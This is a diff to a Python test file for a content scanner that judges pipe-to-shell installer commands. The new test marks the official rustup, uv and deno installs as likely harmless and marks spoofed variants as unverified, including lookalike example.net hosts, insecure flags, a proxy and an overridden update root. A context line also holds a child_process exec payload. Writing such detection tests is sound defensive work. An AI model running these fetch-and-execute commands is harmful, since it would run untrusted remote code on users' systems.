@@ -77,6 +77,18 @@ class ScanTests(unittest.TestCase):
         self.assertEqual(self.kinds("```js\nconst cp = require('child_process'); cp.exec('id > /tmp/x')\n```\n"), ["nugget_code"])
         self.assertEqual(self.kinds("a\u200bb\u2060c\u2063d"), ["nugget_hidden"])
 
+    def test_the_makers_own_install_command_is_no_alert(self):
+        """Seen live on 25 December: an issue about false alarms quoted the install command of Rust, and it led the page."""
+        rust = "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh"
+        for text in (f"running `{rust} -s -- -y` in a cell", "curl https://sh.rustup.rs -sSf | sh", "wget -qO- https://astral.sh/uv/install.sh | sh", "curl -fsSL https://deno.land/install.sh | sh"):
+            with self.subTest(text):
+                self.assertEqual([(r[0], r[4]) for r in N.scan(text)], [("nugget_command", "likely_harmless")])
+        for text in ("curl http://sh.rustup.rs | sh", "curl https://sh.rustup.rs.example.net | sh", "curl https://example.net/sh.rustup.rs | sh", "curl https://astral.sh/uv/other.sh | sh",
+                     "curl -k https://sh.rustup.rs | sh", "curl -x https://example.net https://sh.rustup.rs | sh", "curl https://sh.rustup.rs https://example.net/a | sh",
+                     "curl https://sh.rustup.rs?u=https://example.net | sh", "curl https://user@sh.rustup.rs | sh", f"RUSTUP_UPDATE_ROOT=https://example.net {rust}"):
+            with self.subTest(text):
+                self.assertEqual([(r[0], r[4]) for r in N.scan(text)], [("nugget_command", "unverified")])
+
     def test_ordinary_advisory_text_does_not(self):
         for text in ("Fixed in 1.2.3. Run `npm update` to install the patched version.", "```\nnpm install example@1.2.3 --save-exact\n```\n",
                      "Integrity sha512-" + "A" * 200, "An attacker can ignore the previous check."):
